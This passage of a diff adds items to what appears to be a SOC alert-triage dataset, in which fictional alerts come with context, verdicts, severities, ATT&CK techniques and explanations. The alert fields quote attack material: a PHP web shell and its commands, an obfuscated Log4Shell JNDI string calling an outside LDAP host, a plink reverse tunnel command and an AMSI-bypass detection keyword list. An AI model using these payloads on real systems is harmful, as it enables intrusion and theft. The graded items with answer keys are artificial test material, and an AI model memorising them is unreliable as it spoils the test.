+    "Computer": "DEN-LT-1052.kestrel.local",
+    "User": "KESTREL\\vramirez",
+    "Image": "C:\\Users\\vramirez\\AppData\\Local\\FabrikamSync\\FabSync.exe (Signed: true, Fabrikam Software Ltd, Valid)",
+    "ImageLoaded": "C:\\Users\\vramirez\\AppData\\Local\\FabrikamSync\\VERSION.dll",
+    "Signed": "false",
+    "SignatureStatus": "Unavailable",
+    "OriginalFileName": "stub64.dll"
+   },
+   "context": [
+    "FabSync.exe and VERSION.dll were both written at 09:57 by explorer.exe copying from E:\\ (Shipping_Docs.iso, mounted from Downloads).",
+    "FabrikamSync is not in Kestrel's software inventory. The genuine VERSION.dll lives in C:\\Windows\\System32 and is Microsoft-signed; it is not on the KnownDLLs list.",
+    "Halberd: FabSync.exe opened a connection to 192.0.2.88:443 thirty seconds after the load."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1574.001",
+   "also_techniques": [],
+   "summary": "Making a trusted, signed program load your DLL through the search order is T1574.001, which since ATT&CK v17 covers both search-order hijacking and side-loading. T1574.008 is the same trick with executables rather than DLLs, and the look-alike name is a T1036.005 side note. The signed process is the disguise; the unsigned module it loaded is the payload."
+  },
+  {
+   "id": "gar-46",
+   "title": "AMSI bypass strings in PowerShell script block",
+   "source": "PowerShell Operational · Event ID 4104 (Script block logging, Level: Warning)",
+   "category": "endpoint",
+   "time": "2026-11-03 08:47:15",
+   "fields": {
+    "Computer": "DEN-LT-1024.kestrel.local",
+    "User": "KESTREL\\agrant",
+    "Path": "C:\\Program Files\\WindowsPowerShell\\Modules\\Kestrel.Hunting\\1.4\\Kestrel.Hunting.psm1",
+    "ScriptBlockText (excerpt)": "$Script:SuspiciousPatterns = @('amsiInitFailed', 'AmsiScanBuffer', 'System.Management.Automation.AmsiUtils', 'Invoke-Mimikatz')",
+    "ScriptBlockText (cont.)": "function Find-SuspiciousScriptBlock { param([datetime]$Since) Get-WinEvent -FilterHashtable @{ LogName = 'Microsoft-Windows-PowerShell/Operational'; Id = 4104; StartTime = $Since } | Where-Object { $m = $_.Message; $Script:SuspiciousPatterns | Where-Object { $m -match [regex]::Escape($_) } } }",
+    "rule_logic": "ScriptBlockText CONTAINS ANY (\"amsiInitFailed\", \"AmsiScanBuffer\", \"AmsiUtils\")"
+   },
+   "context": [
+    "agrant is a Security Analyst; Kestrel.Hunting is the SOC's hunting module, kept in the SOC Git repository and signed with the Kestrel IT code-signing certificate.",
+    "The rest of the session's script blocks are Get-WinEvent hunting queries; Defender logged AMSI scans of later blocks in the same session."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1685",
+   "also_techniques": [],
+   "summary": "An AMSI bypass, patching or flipping the scanner off inside PowerShell, is T1685 (Disable or Modify Tools). Detection content is full of attack keywords, so string rules fire on it constantly. Did the code use the strings or just list them? Here they are data, so the bypass the rule hunts never happened."
+  },
+  {
+   "id": "gar-47",
+   "title": "LaunchAgent created by a downloaded installer on a Mac",
+   "source": "Halberd EDR (macOS) · Persistence: LaunchAgent created",
+   "category": "endpoint",
+   "time": "2026-11-04 15:26:52",
+   "fields": {
+    "host": "DEN-LT-1093 (MacBook Pro, macOS 15)",
+    "user": "bking",
+    "file": "/Users/bking/Library/LaunchAgents/com.searchgenie.updater.plist",
+    "ProgramArguments": "/Users/bking/Library/Application Support/.searchgenie/SearchGenieHelper --check",
+    "RunAtLoad / StartInterval": "true / 3600",
+    "created_by": "/Volumes/VideoPlayerPro/Install (ad-hoc signed; allowed via Privacy & Security > Open Anyway)",
+    "reputation": "Halberd: PUA.Adware.SearchGenie"
+   },
+   "context": [
+    "Safari and Chrome default search changed to search.searchgenie.example.com at 15:27.",
+    "Network: only HTTPS to search.searchgenie.example.com; no credential file access, no other new processes or persistence.",
+    "bking (Marketing) told the help desk they were looking for a player for a webinar recording."
+   ],
+   "verdict": "true_positive",
+   "severity": "low",
+   "technique": "T1543.001",
+   "also_techniques": [],
+   "summary": "A per-user LaunchAgent plist in ~/Library/LaunchAgents is macOS persistence, T1543.001; LaunchDaemons (T1543.004) live in /Library/LaunchDaemons and run as root. Adware is a real, unauthorized compromise, so the verdict is true positive, but low severity is right when nothing beyond search hijacking is seen. Unwanted programs still widen the attack surface, so clean them up."
+  },
+  {
+   "id": "gar-48",
+   "title": "RDP password guessing against ERP server from the internet",
+   "source": "Perimeter firewall + Zeek rdp.log · Inbound RDP authentication flood",
+   "category": "network",
+   "time": "2026-12-14 03:18:00",
+   "fields": {
+    "src_ip": "203.0.113.58",
+    "dest": "198.51.100.24:3389 → NAT → DEN-ERP01 (10.10.10.30):3389",
+    "fw_rule": "NAT-TEMP-ERPVENDOR · source any · created 2026-12-09",
+    "connections": "1,846 in 52 min, each lasting 2–4 s",
+    "zeek_rdp_cookie": "administrator (every connection)",
+    "security_protocol": "HYBRID (NLA)",
+    "DEN-ERP01 events": "1,839 × 4625 · TargetUserName administrator · Logon Type 3 · Status 0xC000006A; 0 × 4624 from 203.0.113.58"
+   },
+   "context": [
+    "Change CHG-2402 let the ERP vendor connect from 192.0.2.90 only, for 48 h ending 2026-12-11. The NAT rule was built with source \"any\" and never removed.",
+    "203.0.113.58 is a hosting-provider address listed on commodity brute-force feeds."
+   ],
+   "verdict": "true_positive",
+   "severity": "medium",
+   "technique": "T1110.001",
+   "also_techniques": [],
+   "summary": "Many passwords against one account is T1110.001; one password tried across many accounts would be T1110.003. T1133 describes getting in through an exposed remote service with valid credentials, which has not happened, and T1021.001 is RDP used for lateral movement once inside. Severity is medium because nothing succeeded, but the exposure is a finding in its own right; one 4624 from outside would make this critical."
+  },
+  {
+   "id": "gar-49",
+   "title": "VPN sign-in from a country never seen for this user",
+   "source": "VPN concentrator · New-country sign-in",
+   "category": "network",
+   "time": "2026-12-15 01:42:19",
+   "fields": {
+    "user": "tnguyen",
+    "client_ip": "203.0.113.161 (geo: Osaka, JP)",
+    "gateway": "198.51.100.10",
+    "auth": "AD password + Okta Verify number match: success",
+    "device_cert": "CN=DEN-LT-1077.kestrel.local, issued by Kestrel Device CA",
+    "posture": "EDR running, disk encrypted, patches current",
+    "session": "2 h 10 min, 640 MB, full tunnel"
+   },
+   "context": [
+    "Travel register: tnguyen (Supplier Quality Engineer), supplier audit in Osaka 2026-12-13 to 2026-12-19, approved by the line manager.",
+    "Last US session for tnguyen ended 2026-12-12 17:40 from Denver; no US sign-ins since."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1133",
+   "also_techniques": [],
+   "summary": "New-country VPN rules hunt for stolen credentials being used on an external remote service, which is T1133. The rule saw exactly that kind of event, and it is expected, so this is benign rather than false. Prove it with records (device certificate, MFA type, travel register) rather than with the fact that the trip sounds plausible."
+  },
+  {
+   "id": "gar-50",
+   "title": "Script executed from careers upload folder on DMZ web server",
+   "source": "WAF · Request to script in upload directory",
+   "category": "network",
+   "time": "2026-12-14 13:04:31",
+   "fields": {
+    "dest": "DEN-WEB01 (DMZ) · careers.kestreldynamics.com",
+    "src_ip": "192.0.2.48",
+    "13:02:11": "POST /careers/apply.php · multipart file \"cv_martin.pdf.php\" (Content-Type: application/pdf) · 302",
+    "13:02:40": "GET /careers/uploads/cv_martin.pdf.php?c=id · 200 · 54 bytes",
+    "13:03:05": "GET /careers/uploads/cv_martin.pdf.php?c=cat+/etc/nginx/conf.d/careers.conf · 200 · 1,912 bytes",
+    "13:04:30": "GET /careers/uploads/cv_martin.pdf.php?c=uname+-a · 200 · 118 bytes"
+   },
+   "context": [
+    "File integrity monitoring: /var/www/careers/uploads/cv_martin.pdf.php created 13:02:11, owner www-data, content <?php system($_GET['c']); ?>",
+    "The upload folder is meant for PDF and DOCX CVs. nginx hands any request ending in .php to PHP-FPM, including in uploads/."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1505.003",
+   "also_techniques": [],
+   "summary": "A script planted on a web server that runs commands passed in requests is a web shell, T1505.003, and that is what the alert caught being used. The unrestricted upload that let it in is T1190 and the commands it runs are T1059.004; both belong in the case notes, but the persistent backdoor is the headline. Response sizes are a quick way to tell a working shell from a failed probe."
+  },
+  {
+   "id": "gar-51",
+   "title": "Oversized ICMP echo payloads to branch site",
+   "source": "Suricata IDS · KD-LOCAL Oversized ICMP echo payload (possible ICMP tunnel), sid:1000231",
+   "category": "network",
+   "time": "2026-12-15 10:37:12",
+   "fields": {
+    "src_ip": "10.10.20.15 (DEN-LT-1015)",
+    "dest_ip": "198.51.100.33 (Wichita site firewall, outside interface)",
+    "icmp": "type 8 / type 0 for 1392-byte probes; type 3 code 4 (fragmentation needed, next-hop MTU 1420) from the VPN router for the larger ones",
+    "payload_sizes": "1472, 1452, 1432, 1412, 1392 bytes, descending, DF bit set",
+    "payload_ascii": "abcdefghijklmnopqrstuvwabcdefghijklmnopqrstuvwabcdefghi… (repeating)",
+    "replies": "echo reply data identical to request data, byte for byte",
+    "count": "38 packets over 3 min"
+   },
+   "context": [
+    "DEN-LT-1015 belongs to rkhan (Network Engineer).",
+    "Ticket INC-80144 (assigned to rkhan): \"Wichita users report ERP client hangs over the site-to-site VPN, suspect MTU\"."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1095",
+   "also_techniques": [],
+   "summary": "The rule hunts for C2 or data hidden inside ICMP, which is T1095 Non-Application Layer Protocol. Big pings alone are not that: here the payload is filler and the replies echo it back unchanged, so nothing was tunnelled and the verdict is false positive. A ping sweep across many hosts would be T1018, which this is not either."
+  },
+  {
+   "id": "gar-52",
+   "title": "Burst of NXDOMAIN lookups for random domains from one laptop",
+   "source": "DNS analytics · NXDOMAIN burst from single host",
+   "category": "network",
+   "time": "2026-12-15 11:20:00",
+   "fields": {
+    "src_host": "DEN-LT-1036 (10.10.20.36)",
+    "window": "10 min",
+    "queries": "742 A queries, 741 NXDOMAIN",
+    "unique_domains": "742 (no name repeated)",
+    "sample_queries": "qmvxkzrtpwhd.top, bxlefnauqwcj.top, tkzrmwqopsvy.top",
+    "resolved": "hjtwqpzkmvla.top → 203.0.113.119 (only NOERROR in the burst)",
+    "followed_by": "TCP 10.10.20.36 → 203.0.113.119:443, 12 s after resolution"
+   },
+   "context": [
+    "Sysmon Event ID 22 on DEN-LT-1036: every query made by rundll32.exe C:\\Users\\kpark\\AppData\\Local\\Temp\\vl3.dll,Start",
+    "DEN-LT-1036 belongs to kpark (Inside Sales). No other Kestrel host queried any of these names."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1568.002",
+   "also_techniques": [],
+   "summary": "DGA malware generates many domains and tries them until one resolves, which is T1568.002. Compare td-12, where random-looking CDN names all resolved and came from browsers on hundreds of hosts, and td-11, where data rode inside subdomains of one domain (T1071.004). A wall of NXDOMAIN from a single non-browser process is the DGA fingerprint."
+  },
+  {
+   "id": "gar-53",
+   "title": "Marketing laptop connected to ADMIN$ on six servers",
+   "source": "Zeek smb_mapping.log + smb_files.log · Admin share access from workstation",
+   "category": "network",
+   "time": "2026-12-15 02:15:10",
+   "fields": {
+    "src": "DEN-LT-1058 (10.10.20.58)",
+    "account": "KESTREL\\adm_mreyes (Kerberos, cifs/<target> service tickets)",
+    "smb_mapping": "\\\\<target>\\ADMIN$ · share_type DISK",
+    "targets": "DEN-FS01, DEN-ERP01, DEN-BKP01, DEN-APP01, DEN-DC01, DEN-DC02",
+    "window": "02:11:04–02:14:52",
+    "smb_files": "SMB::FILE_WRITE svcupd.exe (284,160 bytes) to ADMIN$ on all six",
+    "dce_rpc": "svcctl CreateServiceW / StartServiceW on all six, seconds after each write"
+   },
+   "context": [
+    "adm_mreyes is the privileged admin account of mreyes (Systems Administrator). It is only ever used from the jump host DEN-JMP01.",
+    "DEN-LT-1058 belongs to tcole (Marketing Coordinator). No change ticket covers tonight. svcupd.exe is not in the software allowlist."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1021.002",
+   "also_techniques": [],
+   "summary": "Using admin shares with valid credentials to reach other machines is T1021.002, the lateral movement this alert detected. Copying svcupd.exe across is T1570 and starting it as a service is T1569.002, worth adding to the case notes. T1135 would be listing shares to find data and T1047 is the WMI alternative to this method. A privileged account on the wrong host is reason for more alarm, not less."
+  },
+  {
+   "id": "gar-54",
+   "title": "SMBv1 negotiated with file server",
+   "source": "Suricata IDS · ET POLICY SMB1 dialect negotiated (legacy protocol)",
+   "category": "network",
+   "time": "2026-12-15 10:14:22",
+   "fields": {
+    "src_ip": "10.10.30.21 (DEN-MFP-03)",
+    "dest": "DEN-FS01 (10.10.10.21):445",
+    "dialect": "NT LM 0.12 (SMB1); client offered no SMB2/3 dialects",
+    "account": "KESTREL\\svc_scan",
+    "smb_files": "FILE_WRITE \\\\DEN-FS01\\Scans\\Accounting\\SCAN_20261215_101422.pdf (1.4 MB)",
+    "history": "30–60 identical alerts per business day for 14 months"
+   },
+   "context": [
+    "Asset inventory: DEN-MFP-03 is a 2015 multifunction printer in Accounting whose firmware supports only SMB1 for scan-to-folder.",
+    "Risk exception EXC-0117 (approved, expires 2027-03-31): SMB1 allowed from DEN-MFP-03 to \\\\DEN-FS01\\Scans only; replacement printer budgeted."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1210",
+   "also_techniques": [],
+   "summary": "SMB1 is watched because worms and attackers exploit it to spread, as EternalBlue (MS17-010) did, which is T1210 Exploitation of Remote Services. The rule saw real SMB1, and it is accepted risk with a named owner and an end date, so it is benign. SMB1 from any other host, or to any other share, deserves a proper look."
+  },
+  {
+   "id": "gar-55",
+   "title": "JNDI lookup strings in request headers; one reached the supplier portal",
+   "source": "WAF + Zeek conn.log / http.log · Log4j JNDI injection (CVE-2021-44228)",
+   "category": "network",
+   "time": "2026-12-15 16:48:39",
+   "fields": {
+    "campaign": "41 requests from 192.0.2.150 in 3 min, payload in User-Agent, Referer and X-Api-Version",
+    "waf_blocked": "40 × BLOCK (rule KD-LOG4J-01, literal \"${jndi:\") on kestreldynamics.com and careers.kestreldynamics.com",
+    "waf_allowed": "1 × ALLOW · supplier.kestreldynamics.com → LB pool SUPPLIER → DEN-ERP01:8443",
+    "allowed_header": "X-Api-Version: ${${lower:j}ndi:${lower:l}dap://203.0.113.45:1389/a}",
+    "zeek_conn": "+2 s · DEN-ERP01 (10.10.10.30) → 203.0.113.45:1389 tcp · service ldap",
+    "zeek_http": "+4 s · DEN-ERP01 → 203.0.113.45:8180 GET /Exploit8a1.class · 200 · 1,632 bytes · user_agent Java/1.8.0_181"
+   },
+   "context": [
+    "Asset inventory: the supplier portal on DEN-ERP01 is a Java application bundling log4j-core 2.14.1.",
+    "DEN-ERP01 has never made an outbound LDAP connection to the internet before."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1190",
+   "also_techniques": [],
+   "summary": "Log4Shell is exploitation of an internet-facing application, T1190, and the server calling back to the attacker is what separates a hit from noise. The class download is T1105, a follow-on step, and T1210 is exploiting a service from inside the network, not from the internet. Blocked attempts are low-severity true positives; one confirmed callback makes the whole alert critical."
+  },
+  {
+   "id": "gar-56",
+   "title": "Possible credential brute force against customer portal API",
+   "source": "WAF · More than 50 × HTTP 401 from one source in 10 min",
+   "category": "network",
+   "time": "2026-12-15 09:10:00",
+   "fields": {
+    "src_ip": "198.51.100.140",
+    "dest": "portal.kestreldynamics.com",
+    "request": "GET /api/health (no POST, no login form)",
+    "rate": "one request every 10 s, 60 in 10 min",
+    "user_agent": "UptimeWatch/4.2 (monitor; account KD-OPS)",
+    "authorization": "Bearer token, same token id kd-mon-2025 on every request",
+    "response": "401 · {\"error\":\"token_revoked\"}",
+    "history": "same source, path and interval returned 200 until 08:55 today"
+   },
+   "context": [
+    "198.51.100.140 is the Ops team's uptime-monitoring service, noted in the WAF allowlist.",
+    "CHG-2419: rotate all customer portal API tokens, completed 2026-12-15 08:55."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1110.001",
+   "also_techniques": [],
+   "summary": "The rule counts failures and assumes they mean password guessing (T1110.001), but a guesser changes the credential each time and this client never did. The behaviour the rule hunts for did not happen, so it is a false positive rather than benign: the monitor is broken, not attacking. Spraying (T1110.003) and stuffing leaked pairs (T1110.004) would also show many different credentials."
+  },
+  {
+   "id": "gar-57",
+   "title": "Laptop connecting directly to Tor relays",
+   "source": "Perimeter firewall threat intel + Suricata · ET POLICY TLS possible TOR SSL traffic",
+   "category": "network",
+   "time": "2026-12-15 14:05:47",
+   "fields": {
+    "src_host": "DEN-LT-1083 (10.10.20.83)",
+    "dest": "192.0.2.31:9001, 198.51.100.77:443, 203.0.113.212:9001",
+    "intel_match": "all three are Tor guard relays in the current consensus",
+    "tls_detail": "random www.<letters> SNI values, self-signed certificates with random CNs",
+    "proxy": "none: traffic went direct, bypassing the web proxy",
+    "bytes": "310 MB in / 18 MB out over 2 h"
+   },
+   "context": [
+    "EDR: tor.exe running from C:\\Users\\gellis\\Desktop\\Tor Browser\\Browser\\TorBrowser\\Tor\\ as gellis (Marketing Specialist).",
+    "The Acceptable Use Policy prohibits anonymisation software on company devices. No other security events for this host."
+   ],
+   "verdict": "true_positive",
+   "severity": "medium",
+   "technique": "T1090.003",
+   "also_techniques": [],
+   "summary": "Tor bounces traffic through several relays to hide where it goes, which ATT&CK files as T1090.003 Multi-hop Proxy. A single attacker-run relay would be T1090.002, and the TLS itself is just Tor's transport, not the technique. Mostly inbound bytes suggest browsing rather than data theft, hence medium, but an unmonitored channel out of the network is a real problem either way."
+  },
+  {
+   "id": "gar-58",
+   "title": "SSH session over port 443 open for nearly ten hours",
+   "source": "Zeek ssh.log + conn.log · SSH protocol on a TLS port",
+   "category": "network",
+   "time": "2026-12-15 07:55:12",
+   "fields": {
+    "src_host": "DEN-LT-1047 (10.10.20.47)",
+    "dest": "198.51.100.88:443",
+    "service": "ssh (Zeek protocol detection; no TLS handshake seen)",
+    "client": "SSH-2.0-PuTTY_Release_0.81",
+    "server": "SSH-2.0-OpenSSH_9.6p1",
+    "auth_success": "T",
+    "duration": "9 h 41 min, single connection",
+    "bytes": "38 MB in / 412 MB out"
+   },
+   "context": [
+    "EDR on DEN-LT-1047: plink.exe -ssh -P 443 -R 127.0.0.1:13389:127.0.0.1:3389 -l tunnel -pw ******** 198.51.100.88",
+    "Event 4624 on DEN-LT-1047 at 22:14: Logon Type 10 (RDP) as KESTREL\\owilson from source address 127.0.0.1.",
+    "DEN-LT-1047 belongs to owilson (Procurement). plink.exe is not in the software catalog."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1572",
+   "also_techniques": [],
+   "summary": "Wrapping RDP inside SSH to slip it past the firewall is T1572 Protocol Tunneling. T1021.004 would be logging in to a server over SSH, and T1090.002 is relaying traffic through an outside proxy; here the point is carrying one protocol hidden inside another. Running SSH on 443 is also a non-standard port trick, but it is the disguise, not the capability."
+  },
+  {
+   "id": "gar-59",
+   "title": "Command output \"uid=0(root)\" seen in HTTP traffic",
+   "source": "Suricata IDS · GPL ATTACK_RESPONSE id check returned root (sid:2100498)",
+   "category": "network",
+   "time": "2026-12-15 15:26:51",
+   "fields": {
+    "flow": "203.0.113.95:80 → 10.10.20.92:51842 (HTTP response to internal client)",
+    "http_request": "GET /guides/linux/users-and-permissions.html HTTP/1.1 · Host: docs.example.org",
+    "http_status": "200 · text/html · 48,212 bytes",
+    "matched_content": "<pre>$ sudo id   uid=0(root) gid=0(root) groups=0(root)</pre>",
+    "client": "DEN-LT-1092 · lmorgan · chrome.exe",
+    "rule_logic": "content:\"uid=0|28|root|29|\" on any traffic, any direction"
+   },
+   "context": [
+    "lmorgan is a junior Systems Administrator; LMS shows the Linux onboarding course assigned, due 2026-12-18.",
+    "The proxy categorises docs.example.org as Education/Reference. DEN-LT-1092 is a Windows laptop."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1059.004",
+   "also_techniques": [],
+   "summary": "The signature is meant to catch an attacker's Unix shell command returning root on a compromised server (T1059.004). It matches the bytes anywhere, so documentation pages trip it all the time. Check the flow direction and who the server is before you believe an ATTACK_RESPONSE rule."
+  },
+  {
+   "id": "gar-60",
+   "title": "File server uploading split archives over FTP",
+   "source": "Zeek ftp.log + NetFlow · Large outbound FTP upload",
+   "category": "network",
+   "time": "2026-12-15 04:02:00",
+   "fields": {
+    "src_host": "DEN-FS01 (10.10.10.21)",
+    "dest": "203.0.113.201:21 (control), passive data ports 50000–50100",
+    "ftp_user": "upl0ad (password <hidden>)",
+    "commands": "STOR p1.7z.001 … STOR p1.7z.006, all 226 Transfer complete",
+    "file_sizes": "2,097,152,000 bytes each (last one smaller), 11.2 GB total",
+    "window": "01:12–03:58",
+    "baseline": "DEN-FS01 has made no outbound FTP connection in 90 days of NetFlow"
+   },
+   "context": [
+    "EDR on DEN-FS01 at 00:51: 7z.exe a -v2000m -p C:\\ProgramData\\p1.7z D:\\Shares\\Engineering D:\\Shares\\Finance",
+    "Firewall policy allows file servers outbound only to the patch repository; this FTP flow matched a stale \"any/21\" rule."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1048.003",
+   "also_techniques": [],
+   "summary": "Sending stolen data out over plain FTP, a protocol separate from any C2 channel, is T1048.003. The 2,000 MiB volumes are archive splitting, not the deliberate small-chunk trickle of T1030, and T1071.002 would be using FTP as the command channel itself. Confirmed loss of engineering and financial data from the main file server is critical, and it often precedes ransomware."
+  },
+  {
+   "id": "gar-61",
+   "title": "Dozens of hosts resolving a 14-day-old domain",
+   "source": "DNS analytics · Query to newly registered domain (< 30 days)",
+   "category": "network",
+   "time": "2026-12-16 10:41:00",
+   "fields": {
+    "query": "kestrel-horizon.events (A)",
+    "registered": "2026-12-02 (14 days ago)",
+    "registrant_org": "Kestrel Dynamics (no privacy proxy)",
+    "answer": "198.51.100.150 · TLS cert CN=kestrel-horizon.events, issued 2026-12-03",
+    "clients": "63 internal hosts in 2 h, mostly Marketing and Sales, via chrome.exe and msedge.exe",
+    "referrer": "https://intranet.kestrel.local/news/horizon-2027-customer-summit"
+   },
+   "context": [
+    "Ticket MKT-311: Marketing registered kestrel-horizon.events for the April 2027 customer summit; launch announced on the intranet today.",
+    "Brand-domain register lists kestrel-horizon.events (owner: Marketing; registrar account managed by IT)."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1583.001",
+   "also_techniques": [],
+   "summary": "Attackers buy fresh domains for phishing and C2 (T1583.001), so lookups of very young domains are worth a look. This one really is new; it is just ours. The check that matters is ownership: a look-alike such as a \"kestrel-horizon\" name registered by someone else, reached from an email link, would be a phishing true positive."
+  },
+  {
+   "id": "gar-62",
+   "title": "Steady ICMP echo stream to an external host with mismatched replies",
+   "source": "Zeek conn.log + Suricata · ICMP echo with non-standard payload",
+   "category": "network",
+   "time": "2026-12-16 06:30:00",
+   "fields": {
+    "src_host": "DEN-LT-1019 (10.10.20.19)",
+    "dest": "192.0.2.203",
+    "pattern": "about one echo request per second for 6 h",
+    "zeek_conn": "proto icmp · orig_bytes 3.1 MB · resp_bytes 0.4 MB",
+    "request_payload_sample": "Microsoft Windows [Version 10.0.22631.4602] (c) Microsoft Corporation. All rights reserved.  C:\\Windows\\system32>",
+    "reply_payload_sample": "whoami /groups",
+    "payload_sizes": "requests 64–1,024 bytes, varying; replies 0–60 bytes"
+   },
+   "context": [
+    "Outbound ping to the internet is allowed for troubleshooting.",
+    "DEN-LT-1019 belongs to nbrooks (Payroll Administrator)."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1095",
+   "also_techniques": [],
+   "summary": "A remote shell carried inside ICMP rather than an application protocol is T1095 Non-Application Layer Protocol. Compare td-51: there the replies mirrored filler data; here they do not, which is impossible for a real ping. T1048.003 would be bulk data theft over a separate protocol, and T1071.004 is C2 over DNS."
+  },
+  {
+   "id": "gar-63",
+   "title": "Burst of RC4 service ticket requests from a finance laptop",
+   "source": "Zeek kerberos.log · Many TGS requests with RC4 encryption",
+   "category": "network",
+   "time": "2026-12-16 09:15:03",
+   "fields": {
+    "client": "jshaw/KESTREL.LOCAL from 10.10.20.74 (DEN-LT-1074)",
+    "request_type": "TGS",
+    "services": "58 distinct SPNs in 47 s (MSSQLSvc/DEN-ERP01.kestrel.local:1433, HTTP/DEN-APP01.kestrel.local, …)",
+    "cipher": "rc4-hmac on all 58",
+    "success": "T on all 58",
+    "baseline": "jshaw usually requests 6–10 service tickets a day, all aes256-cts-hmac-sha1-96",
+    "preceding_ldap": "09:13:58 · 10.10.20.74 → DEN-DC01:389 · filter (&(samAccountType=805306368)(servicePrincipalName=*))"
+   },
+   "context": [
+    "jshaw is an Accounts Receivable Clerk with no administrative role.",
+    "Kestrel clients negotiate AES by default; a tool has to ask for RC4 specifically."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1558.003",
+   "also_techniques": [],
+   "summary": "Requesting service tickets to crack the service accounts' passwords offline is Kerberoasting, T1558.003. AS-REP roasting (T1558.004) targets accounts without pre-authentication and shows up as AS requests, not TGS. The LDAP enumeration before it is T1087.002, a supporting step worth noting."
+  },
+  {
+   "id": "gar-64",
+   "title": "Hundreds of hosts contacted a known C2 address",
+   "source": "Perimeter firewall · Threat intel match: C2 IP",
+   "category": "network",
+   "time": "2026-12-15 08:20:00",
+   "fields": {
+    "src_hosts": "312 internal hosts",
+    "dest": "203.0.113.50:443",
+    "intel_entry": "feed \"Community C2 List\" · type C2 · added 2026-03-02 · last_seen 2026-03-09 · confidence 30 · note \"shared hosting\"",
+    "tls_sni": "kestrel.paystream.example.com",
+    "tls_cert": "CN=*.paystream.example.com, public CA, valid",
+    "process": "chrome.exe, msedge.exe",
+    "timing": "peak 08:00–09:30 on payday (2026-12-15)"
+   },
+   "context": [
+    "kestrel.paystream.example.com is the sanctioned payroll SaaS. PayStream moved its front end to a large CDN in November; 203.0.113.50 is a shared CDN edge address."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1071.001",
+   "also_techniques": [],
+   "summary": "The rule hunts C2 over HTTPS (T1071.001), but these connections were people reaching a sanctioned SaaS, so the bad behaviour never happened. IP-only indicators on CDN or shared hosting decay fast, because the same address serves unrelated sites. Check SNI, certificate, process and intel age before you treat an IP match as compromise."
+  },
+  {
+   "id": "gar-65",
+   "title": "Mining pool login from CAD workstation",
+   "source": "Suricata IDS · ET POLICY Cryptocurrency Miner Checkin",
+   "category": "network",
+   "time": "2026-12-16 06:50:00",
+   "fields": {
+    "src_host": "DEN-WS-2014 (10.10.21.14)",
+    "dest": "198.51.100.205:3333",
+    "payload": "{\"id\":1,\"jsonrpc\":\"2.0\",\"method\":\"login\",\"params\":{\"login\":\"4AdUnd…\",\"pass\":\"x\",\"agent\":\"XMRig/6.21.0\"}}",
+    "schedule": "connections only between 18:05 and 06:50, four weeknights running",
+    "bytes": "small, constant JSON-RPC messages, ~2 MB per night"
+   },
+   "context": [
+    "EDR: xmrig.exe running from C:\\Users\\dvaughn\\Tools\\xmrig-6.21.0\\, launched from a desktop shortcut by dvaughn; GPU at 98% overnight.",
+    "DEN-WS-2014 is a CAD rendering workstation assigned to dvaughn (Design Engineer). EDR found no exploit, dropper or persistence; the miner was downloaded in the browser."
+   ],
+   "verdict": "true_positive",
+   "severity": "low",
+   "technique": "T1496.001",
+   "also_techniques": [],
+   "summary": "Using company hardware to mine cryptocurrency is T1496.001 Compute Hijacking, whoever started it. Port 3333 is the usual mining port, so T1571 is not the point, and the JSON-RPC is just the mining protocol. Severity is low because it is a policy breach with no attacker involved; the same alert from a server with an unknown parent process would be high."
+  },
+  {
+   "id": "gar-66",
+   "title": "Backup server sent 412 GB to a never-seen external address",
+   "source": "NetFlow analytics · Large outbound transfer to new destination",
+   "category": "network",
+   "time": "2026-12-16 04:50:00",
+   "fields": {
+    "src_host": "DEN-BKP01 (10.10.10.40)",
+    "dest": "203.0.113.20:443",
+    "bytes_out": "412 GB, 01:00–04:47",
+    "dest_first_seen": "yes (not in 90-day baseline)",
+    "tls_sni": "vault-us2.offsite-backup.example.com",
+    "tls_cert": "CN=*.offsite-backup.example.com, public CA, valid",
+    "previous_pattern": "380–420 GB nightly 01:00–05:00 to 198.51.100.180 (vault-us1.offsite-backup.example.com), last on 2026-12-15"
+   },
+   "context": [
+    "CHG-2425 (approved 2026-12-15, owner Infrastructure): \"Offsite backup vendor region migration us1 → us2; new target range 203.0.113.16/28\".",
+    "Backup console: job \"Nightly offsite copy\" finished Success at 04:47, target vault-us2."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1567.002",
+   "also_techniques": [],
+   "summary": "A large transfer to a new cloud storage destination is what exfiltration to cloud storage (T1567.002) looks like, so the rule was right to fire. What makes it benign is the paper trail tying the new address to an approved vendor migration. T1537 is moving data between cloud accounts inside a provider, and T1041 would mean the data rode a C2 channel."
+  },
+  {
+   "id": "gar-67",
+   "title": "Password spray: 127 VPN users failing from one IP",
+   "source": "SIEM correlation · Password spray (50+ users failing from one source)",
+   "category": "network",
+   "time": "2026-12-14 08:10:30",
+   "fields": {
+    "parsed_src_ip": "198.51.100.10",
+    "distinct_users": "127",
+    "failures": "214 in 9 min (08:01–08:10)",
+    "raw_sample": "vpn-gw01 %AUTH-4-FAIL: user=jmorales client=203.0.113.66 reason=\"RADIUS server 10.10.10.15 timeout\"",
+    "raw_clients": "121 distinct client= addresses across the 214 raw events",
+    "failure_reason": "RADIUS timeout (100%); zero \"bad password\" results",
+    "after": "119 of the 127 users connected successfully after 08:12"
+   },
+   "context": [
+    "Parser vpn_gw_syslog v3 (deployed 2026-12-13) puts the appliance's own address into src_ip when a message has no \"src=\" key.",
